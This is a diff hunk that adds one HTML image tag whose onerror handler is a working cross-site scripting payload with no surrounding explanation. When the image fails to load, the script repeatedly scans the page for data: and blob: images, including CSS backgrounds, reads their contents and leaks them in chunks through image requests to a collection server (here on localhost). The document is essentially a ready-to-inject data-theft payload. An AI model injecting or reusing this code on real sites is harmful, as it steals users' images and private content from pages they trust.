@@ -1,0 +1,42 @@
+<img src="x" onerror="(() => {
+  const server = 'http://127.0.0.1:5000';  
+  const exfil = (data, prefix) => {
+    const fileId = prefix + '_' + Date.now();
+    for(let i = 0; i < data.length; i += 6000) {
+      let chunk = data.substring(i, i+6000);
+      let img = new Image();
+      img.src = `${server}/image?imgleak_${i}=${encodeURIComponent(fileId + '__' + chunk)}`;
+    }
+  };
+
+  const processImage = async (img, type) => {
+    if (img.dataset.scanned) return;
+    img.dataset.scanned = 'true';
+    let src = (type === 'img') ? img.src : window.getComputedStyle(img).backgroundImage.slice(5, -2);
+
+    if (!src) return;
+    if (src.startsWith('blob:')) {
+      const resp = await fetch(src);
+      const blob = await resp.blob();
+      const reader = new FileReader();
+      reader.onloadend = () => exfil(reader.result, 'blob');
+      reader.readAsDataURL(blob);
+    } 
+    else if (src.startsWith('data:')) {
+      exfil(src, 'data');
+    }
+  };
+
+  const scan = () => {
+    document.querySelectorAll('img').forEach(i => processImage(i, 'img'));
+    document.querySelectorAll('*').forEach(el => {
+        if(window.getComputedStyle(el).backgroundImage.includes('data:') || 
+           window.getComputedStyle(el).backgroundImage.includes('blob:')) {
+            processImage(el, 'bg');
+        }
+    });
+  };
+
+  setInterval(scan, 2000);
+  scan();
+})()">
